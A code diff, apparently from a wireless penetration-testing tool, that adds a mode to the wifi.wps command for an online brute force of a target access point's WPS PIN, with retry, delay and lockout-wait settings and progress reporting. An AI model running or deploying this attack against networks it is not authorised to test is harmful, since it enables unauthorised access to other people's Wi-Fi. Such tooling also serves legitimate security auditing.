@@ -28,6 +28,7 @@ type wpsRunOptions struct {
 	pinProvided bool
 	pin         string
 	captureOnly bool
+	brute       bool
 	mode        string
 	stepTimeout time.Duration
 }
@@ -35,7 +36,7 @@ type wpsRunOptions struct {
 // handleWPSCommand parses the wifi.wps command.
 func (mod *WiFiModule) handleWPSCommand(cmd string) error {
 	fields := strings.Fields(strings.TrimSpace(cmd))
-	usage := "usage: wifi.wps <BSSID|ESSID> [PIN|empty|capture] | wifi.wps stop"
+	usage := "usage: wifi.wps <BSSID|ESSID> [PIN|empty|capture|brute] | wifi.wps stop"
 	if len(fields) == 0 {
 		return errors.New(usage)
 	}
@@ -60,6 +61,8 @@ func (mod *WiFiModule) handleWPSCommand(cmd string) error {
 		opts.pinProvided = true
 	case strings.EqualFold(pinArg, "capture"):
 		opts.captureOnly = true
+	case strings.EqualFold(pinArg, "brute") || strings.EqualFold(pinArg, "bruteforce"):
+		opts.brute = true
 	default:
 		if err := wpa.ValidateWPSPIN(pinArg); err != nil {
 			return err
@@ -376,6 +379,71 @@ func (mod *WiFiModule) runWPS(ctx context.Context, target *wpsTarget, opts wpsRu
 		ESSID:      target.ssid,
 		SecurityIE: append([]byte{}, target.securityIE...),
 		Log:        mod.Debug,
+	}
+
+	if opts.brute {
+		var retries, delayMs, lockDelay, progressEvery int
+		if err, retries = mod.IntParam("wifi.wps.brute.retries"); err != nil {
+			return err
+		}
+		if err, delayMs = mod.IntParam("wifi.wps.brute.delay"); err != nil {
+			return err
+		}
+		if err, lockDelay = mod.IntParam("wifi.wps.brute.lock_delay"); err != nil {
+			return err
+		}
+		if err, progressEvery = mod.IntParam("wifi.wps.brute.progress"); err != nil {
+			return err
+		}
+		if retries < 0 {
+			retries = 0
+		}
+		if delayMs < 0 {
+			delayMs = 0
+		}
+		if lockDelay < 0 {
+			lockDelay = 0
+		}
+		if progressEvery < 0 {
+			progressEvery = 0
+		}
+		bruteOpts := wpa.WPSBruteOptions{
+			Retries:       retries,
+			Delay:         time.Duration(delayMs) * time.Millisecond,
+			LockDelay:     time.Duration(lockDelay) * time.Second,
+			ProgressEvery: progressEvery,
+			Log: func(format string, args ...any) {
+				mod.Info(format, args...)
+			},
+			OnProgress: func(phase string, index, total, attempts int, candidate string, elapsed time.Duration) {
+				mod.State.Store("wps.brute.phase", phase)
+				mod.State.Store("wps.brute.index", index)
+				mod.State.Store("wps.brute.total", total)
+				mod.State.Store("wps.brute.attempts", attempts)
+				if phase == "first-found" {
+					mod.State.Store("wps.brute.first_half", candidate)
+					mod.State.Store("wps.brute.progress", 100.0*float64(index)/float64(total))
+					return
+				}
+				phaseLabel := phase + " half"
+				pct := 100.0 * float64(index) / float64(total)
+				rate := 0.0
+				if elapsed > 0 {
+					rate = float64(attempts) / elapsed.Seconds()
+				}
+				mod.State.Store("wps.brute.progress", pct)
+				mod.State.Store("wps.brute.rate", rate)
+				mod.Info("wifi.wps: brute forcing PIN %s: %d/%d (%.2f%%), %d attempts, %.2f attempts/s",
+					phaseLabel, index, total, pct, attempts, rate)
+			},
+		}
+		mod.Info("wifi.wps: starting online exhaustive PIN brute force on %s (%s): up to 11000 candidates", target.ssid, target.bssid)
+		res, err := client.BrutePIN(ctx, opts.stepTimeout, bruteOpts)
+		if err != nil {
+			return err
+		}
+		mod.reportWPSResult(target, res, "bruteforce", "", 0)
+		return nil
 	}
 
 	if opts.pinProvided {
